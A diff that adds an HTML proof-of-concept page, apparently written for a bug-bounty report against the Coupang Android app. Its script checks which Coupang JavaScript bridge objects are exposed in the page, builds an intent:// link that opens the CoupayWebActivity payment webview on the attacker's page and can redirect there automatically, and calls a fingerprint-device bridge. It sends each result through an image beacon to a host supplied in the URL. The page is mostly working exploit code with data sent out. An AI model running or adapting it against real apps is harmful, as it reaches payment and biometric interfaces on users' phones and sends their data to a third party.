@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="robots" content="noindex,nofollow">
+<title>pay test</title>
+<style>body{font:15px/1.4 sans-serif;margin:16px;word-break:break-all}pre{background:#f3f3f3;padding:8px;white-space:pre-wrap}a{display:block;margin:12px 0;padding:12px;background:#eef}</style></head>
+<body>
+<h3>pay webview test</h3>
+<p>Security research test page (HackerOne researcher root_geek280). Lists objects only; no payment action is performed.</p>
+<pre id="out"></pre>
+<script>
+(function () {
+  var qs = new URLSearchParams(location.search), x = qs.get('x') || '', stage = qs.get('stage') || '1';
+  var out = document.getElementById('out');
+  function send(k, d) { if (!x) return; try { new Image().src = x + (x.indexOf('?') < 0 ? '?' : '&') + 'k=' + encodeURIComponent(k) + '&d=' + encodeURIComponent(d); } catch (e) {} }
+  var names = ['CoupangRocketBi','RocketpayFingerprint','rocketPayOcr','CoupangAppUtil','CoupangGnbControl','CoupangSyncTitle','CoupangWebEvent','CoupangAppTracking','CoupangEatsLegacyPayment','CoupangEatsGlobalPayment','CoupangWebView','eatsWebTrackingHandlers','CoupangPaymentUtils','CoupangApp','messageHandlers'];
+  var present = names.filter(function (n) { return typeof window[n] === 'object'; });
+  out.textContent = 'stage: ' + stage + '\norigin: ' + location.origin + '\nUA: ' + navigator.userAgent + '\npresent: ' + present.join(', ');
+  send('c_stage' + stage, present.join(','));
+  if (stage === '2' && window.RocketpayFingerprint) {
+    window.pocAvail = function () { var a = [].slice.call(arguments).join('|'); out.textContent += '\nisFingerprintDeviceAvailable -> ' + a; send('fp_device', a); };
+    try { window.RocketpayFingerprint.isFingerprintDeviceAvailable('pocAvail'); } catch (e) { out.textContent += '\nerr ' + e; }
+  }
+  if (stage === '1') {
+    var me = location.origin + location.pathname + '?stage=2' + (x ? '&x=' + encodeURIComponent(x) : '');
+    var P = ['com','coupang','mobile','eats'].join('.');
+    var href = 'intent://x/?url=' + encodeURIComponent(me) + '#Intent;scheme=https;component=' + P + '/com.coupang.mobile.user.mvvm.loyalty.coupay.CoupayWebActivity;end';
+    var a = document.createElement('a'); a.href = href; a.id = 'go'; a.textContent = 'open pay webview -> ' + href; document.body.appendChild(a);
+    if (qs.get('auto') === '1') setTimeout(function () { location.href = href; }, 1500);
+  }
+})();
+</script>
+</body></html>
